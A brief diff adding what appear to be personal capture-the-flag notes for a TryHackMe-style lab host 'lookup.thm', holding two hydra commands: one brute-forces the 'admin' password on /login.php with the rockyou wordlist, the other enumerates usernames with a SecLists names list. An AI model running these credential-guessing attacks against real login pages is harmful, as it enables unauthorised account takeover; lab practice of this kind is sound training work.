@@ -1,0 +1,5 @@
+brute force psswords :
+hydra -l admin -P /usr/share/wordlists/rockyou.txt lookup.thm http-post-form "/login.php:username=^USER^&password=^PASS^:Wrong" -f
+
+brute force username : 
+hydra -p aaa -L /usr/share/wordlists/SecLists/Usernames/Names/names.txt lookup.thm http-post-form "/login.php:username=^USER^&password=^PASS^:username"
